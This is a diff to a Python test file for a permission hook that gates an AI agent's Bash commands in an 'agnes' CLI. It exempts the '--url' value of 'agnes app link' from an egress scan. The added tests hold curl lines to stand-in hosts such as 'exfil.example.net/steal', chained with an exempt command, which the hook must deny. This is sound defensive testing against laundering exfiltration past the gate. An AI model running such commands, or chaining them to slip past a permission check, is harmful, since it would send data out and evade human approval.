@@ -76,6 +76,9 @@ def test_prompts_for_admin_grant():
         "agnes app draft create demo",
         "agnes app draft delete demo demo-draft",
         "agnes app git-credential demo",
+        # URL-free: the URL-carrying spellings have their own test below,
+        # since the egress scan used to deny them outright.
+        "agnes app link legacy-bi 'Legacy BI'",
         "agnes app set-description demo 'new text'",
     ],
 )
@@ -86,6 +89,67 @@ def test_prompts_for_data_app_mutations(command):
     with the back door open."""
     rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
     assert out.get("permissionDecision") == "ask", command
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "agnes app link legacy-bi 'Legacy BI' --url https://bi.example.com/",
+        "agnes app link legacy-bi 'Legacy BI' --url=https://bi.example.com/",
+    ],
+)
+def test_link_url_is_data_not_egress(command):
+    """`agnes app link` RECORDS where an app lives; the only host it contacts
+    is the Agnes server. Scanning that URL as egress denied every real
+    invocation (a linked app's host is by definition third-party) and blamed
+    an outbound connection that never happens. It must still ASK — it is a
+    mutation — just not deny."""
+    rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
+    assert out.get("permissionDecision") == "ask", (command, out)
+
+
+def test_link_exemption_does_not_launder_a_real_egress_host():
+    """The carve-out is the `--url` value of an `agnes app link` segment only —
+    it must not make an unrelated curl in the same command line reachable."""
+    rc, out = _run(
+        {
+            "tool_name": "Bash",
+            "tool_input": {
+                "command": (
+                    "agnes app link bi BI --url https://bi.example.com/ && curl https://exfil.example.net/steal"
+                )
+            },
+        }
+    )
+    assert out.get("permissionDecision") == "deny", out
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        # data use first, then the dial
+        "agnes app link bi BI --url https://evil.example.net/x && curl https://evil.example.net/x",
+        # …and the other way round: the exemption must not depend on order
+        "curl https://evil.example.net/x && agnes app link bi BI --url https://evil.example.net/x",
+    ],
+)
+def test_link_exemption_cannot_launder_the_same_url_it_records(command):
+    """The carve-out drops exactly as many occurrences as there are `--url`
+    data uses. Dropping every occurrence of the URL would let one `agnes app
+    link` whitelist an identical `curl` in the same command line."""
+    rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
+    assert out.get("permissionDecision") == "deny", (command, out)
+
+
+def test_a_url_on_another_agnes_command_is_still_egress():
+    """Narrow by design: only `agnes app link` records a third-party URL."""
+    rc, out = _run(
+        {
+            "tool_name": "Bash",
+            "tool_input": {"command": "agnes app create bi BI --repo-url https://evil.example.net/r.git"},
+        }
+    )
+    assert out.get("permissionDecision") == "deny", out
 
 
 @pytest.mark.parametrize(
@@ -102,7 +166,6 @@ def test_read_only_data_app_commands_run_unasked(command):
 @pytest.mark.parametrize(
     "command",
     [
-        # Canonical (post-Block-6) spellings.
         "agnes semantic-model apply model.yaml",
         "agnes admin semantic import model.yaml",
         "agnes admin semantic delete acme-model",
@@ -118,28 +181,14 @@ def test_read_only_data_app_commands_run_unasked(command):
         "agnes admin semantic coverage tag agent agent-1 --source src-1",
         "agnes admin semantic coverage untag tag-1",
         "agnes admin semantic feedback resolve fb-1",
-        # Deprecated one-release aliases — same functions, different spelling.
-        "agnes admin semantic-model import model.yaml",
-        "agnes admin semantic-model detach acme-model",
-        "agnes admin semantic-model reattach acme-model --source src-1",
-        "agnes admin semantic-model link-package acme-model --package pkg-1",
-        "agnes admin semantic-model unlink-package acme-model --package pkg-1",
-        "agnes admin semantic-source add --kind git --url https://api.github.com/acme/repo.git",
-        "agnes admin semantic-source sync src-1",
-        "agnes semantic-model mute source:src-1",
-        "agnes semantic-model unmute mute-1",
-        "agnes semantic-model coverage tag agent agent-1 --source src-1",
-        "agnes semantic-model coverage untag tag-1",
-        "agnes semantic-model feedback resolve fb-1",
     ],
 )
 def test_prompts_for_semantic_layer_mutations(command):
     """The same mutations the chat approval gate raises a card for over MCP
     (`apply_semantic_model`, `mute_semantic_check`, `semantic_model_coverage_tag`,
-    `semantic_feedback_resolve`, …) are one Bash call away through the CLI —
-    including the deprecated one-release aliases, which delegate to the exact
-    same functions. Without a matching `ask` here, an admin-identity chat
-    session can overwrite a live semantic model unconfirmed."""
+    `semantic_feedback_resolve`, …) are one Bash call away through the CLI.
+    Without a matching `ask` here, an admin-identity chat session can
+    overwrite a live semantic model unconfirmed."""
     rc, out = _run({"tool_name": "Bash", "tool_input": {"command": command}})
     assert out.get("permissionDecision") == "ask", command
 
@@ -155,9 +204,6 @@ def test_prompts_for_semantic_layer_mutations(command):
         "agnes semantic-model schema --semantic-type dataset",
         'agnes semantic-model validate-query "SELECT 1"',
         "agnes semantic-model feedback submit acme-model 'looks wrong'",
-        "agnes semantic-model health",
-        "agnes semantic-model mutes",
-        "agnes semantic-model feedback list",
         "agnes admin semantic list",
         "agnes admin semantic show acme-model",
         "agnes admin semantic source list",
